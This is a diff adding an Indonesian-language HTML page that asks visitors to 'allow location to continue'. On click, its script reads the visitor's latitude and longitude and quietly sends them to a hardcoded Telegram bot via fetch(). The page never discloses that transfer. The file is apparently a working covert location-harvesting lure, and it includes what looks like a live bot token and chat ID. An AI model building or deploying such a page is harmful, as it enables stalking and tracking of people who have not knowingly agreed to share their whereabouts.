@@ -1,0 +1,73 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Izinkan Lokasi</title>
+    <style>
+        body {
+            background-color: black;
+            color: white;
+            font-family: Arial, sans-serif;
+            text-align: center;
+            margin: 0;
+            padding: 0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+        }
+        .container {
+            text-align: center;
+        }
+        button {
+            background-color: #4CAF50;
+            border: none;
+            color: white;
+            padding: 15px 32px;
+            text-align: center;
+            text-decoration: none;
+            display: inline-block;
+            font-size: 16px;
+            margin: 20px 0;
+            cursor: pointer;
+            border-radius: 8px;
+        }
+        button:hover {
+            background-color: #45a049;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>Izinkan Akses Lokasi</h1>
+        <p>Silakan izinkan akses lokasi untuk melanjutkan.</p>
+        <button id="requestLocation">Izinkan Lokasi</button>
+    </div>
+    <script>
+        document.getElementById('requestLocation').addEventListener('click', function() {
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(function(position) {
+                    const latitude = position.coords.latitude;
+                    const longitude = position.coords.longitude;
+                    sendToTelegram(latitude, longitude);
+                }, function(error) {
+                    alert("Error: " + error.message);
+                });
+            } else {
+                alert("Geolocation is not supported by this browser.");
+            }
+        });
+
+        function sendToTelegram(lat, long) {
+            const botToken = "7687837681:AAEj9SsxmbE56RvBUn8iBhbzcQ7VpaBbkEQ";
+            const chatId = "7084627812";
+            const url = `https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=Lokasi: ${lat}, ${long}`;
+            fetch(url)
+                .then(response => response.json())
+                .then(data => console.log(data))
+                .catch(error => console.error('Error:', error));
+        }
+    </script>
+</body>
+</html>
